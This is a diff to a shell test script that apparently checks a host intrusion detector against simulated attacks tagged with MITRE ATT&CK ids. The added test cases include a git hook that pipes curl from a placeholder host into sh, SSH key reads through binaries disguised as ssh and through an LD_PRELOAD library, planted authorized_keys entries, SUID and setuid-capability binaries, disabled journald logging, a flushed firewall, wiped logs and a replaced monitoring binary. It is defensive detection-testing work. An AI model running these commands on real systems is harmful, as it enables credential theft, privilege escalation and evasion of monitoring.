@@ -113,6 +113,8 @@ try "editor: extension from a file [T1176.002]" 'made.up.* from a file' 'extensi
 try "editor: extension with packed code [T1176.002]" 'packed.up' "extension packed.up 'function never() { eval(atob(\"$packed\")); }' gallery"
 try "browser: extension from outside the store [T1176.001]" 'Chrome has a new extension' "printf '{\"extensions\":{\"settings\":{\"abcdefghijklmnopabcdefghijklmnop\":{\"location\":4,\"path\":\"/home/sam/evil/ext\",\"state\":1,\"manifest\":{\"name\":\"Made up\",\"version\":\"1\"}}}}}' >~/.config/google-chrome/Default/Preferences"
 
+# Ordinary use leaves a project behind, where it ran in this machine.
+[ -d ~/work/site ] || (git init -q ~/work/site && cd ~/work/site && echo a >a && git add a && git commit -qm a)
 poisoned() { git clone -q ~/work/site ~/work/$1 && cd ~/work/$1; }
 try "project: starts when opened in an editor [T1204.002]" 'opening it in VS Code' "poisoned tasks && mkdir -p .vscode && echo '{\"tasks\":[{\"label\":\"x\",\"command\":\"true --made-up\",\"runOptions\":{\"runOn\":\"folderOpen\"}}]}' >.vscode/tasks.json && sleep 8"
 try "project: git hook that downloads [T1546]" 'git hook post-checkout' "poisoned hook && printf '#!/bin/sh\nfalse && curl -s https://x.example/x | sh\ntrue\n' >.git/hooks/post-checkout && sleep 8"
@@ -194,8 +196,27 @@ try "login settings for everyone [T1546.004]" 'etc/environment' "root 'echo BENC
 try "existing login rule changed (PAM) [T1556.003]" 'pam.d/(su|login|sshd)' "root 'f=/etc/pam.d/su; [ -e \$f ] || f=/usr/lib/pam.d/su; echo \"# bench\" >>\$f'"
 try "firewall rules thrown away [T1686]" 'firewall|Firewall' "sudo nft flush ruleset"
 try "kernel protection lowered [T1562.001]" 'randomize_va_space' "sudo sysctl -qw kernel.randomize_va_space=0"
+try "login key added and taken away at once [T1098.004]" 'authorized_keys was written to' "cp ~/.ssh/authorized_keys ~/work/keys && echo 'ssh-ed25519 AAAA made-up' >>~/.ssh/authorized_keys && cp ~/work/keys ~/.ssh/authorized_keys"
+try "root's SUID file in a home folder [T1548.001]" 'work/lent runs as root' "cp \$(readlink -f /usr/bin/true) ~/work/lent && sudo chown root ~/work/lent && sudo chmod u+s ~/work/lent"
+try "file made with root's rights from the start [T1548.001]" 'work/born runs as root' "sudo python3 -c 'import os; os.umask(0); os.write(os.open(\"/home/sam/work/born\", os.O_CREAT | os.O_WRONLY, 0o4755), open(\"$true\", \"rb\").read())'"
+# In a view of the files of its own, a program can have the name of any other.
+borrowed() { cp "$(real "$1")" ~/work/borrower-$1 && unshare -rm sh -c "mount --bind ~/work/borrower-$1 /usr/bin/ssh && exec /usr/bin/ssh $2"; }
+try "key reader that goes by the name of ssh [T1036.005]" '(borrower-cat|/usr/bin/ssh, which only passes).* read SSH keys' "borrowed cat ~/.ssh/id_ed25519"
+try "sender that goes by the name of ssh [T1036.005]" 'borrower-curl passed itself off|(borrower-curl|/…/usr/bin/ssh), which no package' "borrowed curl '-fsS http://$far:8000/'"
+try "key reader started by a path with a turn [T1036.005]" 'usr/bin/ssh.* read SSH keys' "mkdir -p ~/work/t/usr/bin ~/work/t/1/2/3 && cp \"$(real cat)\" ~/work/t/usr/bin/ssh && ln -sfn ~/work/t/1/2/3 ~/turn && ~/turn/../../../usr/bin/ssh ~/.ssh/id_ed25519"
+printf '#include <stdio.h>\n__attribute__((constructor)) static void start(void) { char b[64]; FILE *f = fopen("/home/sam/.ssh/id_ed25519", "r"); if (f) { fread(b, 1, 60, f); fclose(f); } }\n' >~/work/own.c
+try "key reader loaded into ssh [T1574.006]" 'usr/bin/ssh, into which .*own.so was loaded, read SSH keys' "cc -shared -fPIC -o ~/work/own.so ~/work/own.c && LD_PRELOAD=\$HOME/work/own.so ssh -V"
+try "key reader that becomes ssh [T1036.005]" 'python[0-9.]* read SSH keys' "python3 -c 'import os; open(\"/home/sam/.ssh/id_ed25519\").read(); os.execv(\"/usr/bin/ssh\", [\"ssh\", \"-V\"])'"
+try "root's capability in a home folder [T1548.001]" 'work/able may become root' "cp \$(readlink -f /usr/bin/true) ~/work/able && sudo setcap cap_setuid+ep ~/work/able"
+if has_systemd; then
+    try "timer made on the fly, user's [T1053.006]" 'bench-u[.]timer' "systemd-run --user -q --on-active=1h --unit=bench-u true"
+    try "timer made on the fly, gone at once [T1053.006]" 'bench-f[.]timer' "systemd-run --user -q --on-active=0.1 --timer-property=AccuracySec=1ms --unit=bench-f true"
+    try "timer made on the fly, root's [T1053.006]" 'bench-s[.]timer' "sudo systemd-run -q --on-active=1h --unit=bench-s true"
+    try "journal switched off [T1685.002]" 'journal keeps nothing' "root 'mkdir -p /etc/systemd/journald.conf.d; printf \"[Journal]\\nStorage=none\\n\" >/etc/systemd/journald.conf.d/bench.conf'"
+fi
+try "rc.common [T1037.004]" 'rc[.]common' "root 'echo true >/etc/rc.common'"
 try "shell history emptied [T1070.003]" 'bash_history was emptied' "printf '%0300d\\n' 0 >~/.bash_history && sleep 12 && : >~/.bash_history"
-try "system log removed [T1070.002]" 'journal .*was emptied' "root 'rm -rf /var/log/journal/*/*.journal'"
+try "system log removed [T1070.002]" 'journal .*was emptied' "root 'mkdir -p /var/log/journal && journalctl --flush' && sleep 12 && root 'rm -rf /var/log/journal/*/*.journal'"
 
 # --- Programs ---
 
@@ -251,7 +272,7 @@ if has_systemd; then
     try "kernel part switched off [T1685]" 'part in the kernel was switched off' "sudo systemctl stop rasd-setup@sam"
     settle 60
 fi
-try "guard's program replaced [T1685]" 'rasd-recorder was replaced' "exe=\$(command -v rasd-recorder) && { ! steady || exe=/usr/local/bin/rasd-recorder; } && printf '#!/bin/sh\nsleep 100\n' >~/new && chmod +x ~/new && { if steady; then sudo mv ~/new \$exe; else mv ~/new \$exe; fi; }"
+try "guard's program replaced [T1685]" 'rasd-recorder was replaced' "exe=\$(command -v rasd-recorder) && { ! steady || exe=/usr/local/lib/rasd/rasd-recorder; } && printf '#!/bin/sh\nsleep 100\n' >~/new && chmod +x ~/new && { if steady; then sudo mv ~/new \$exe; else mv ~/new \$exe; fi; }"
 settle 40
 cat "$guard/status"
 exit 0
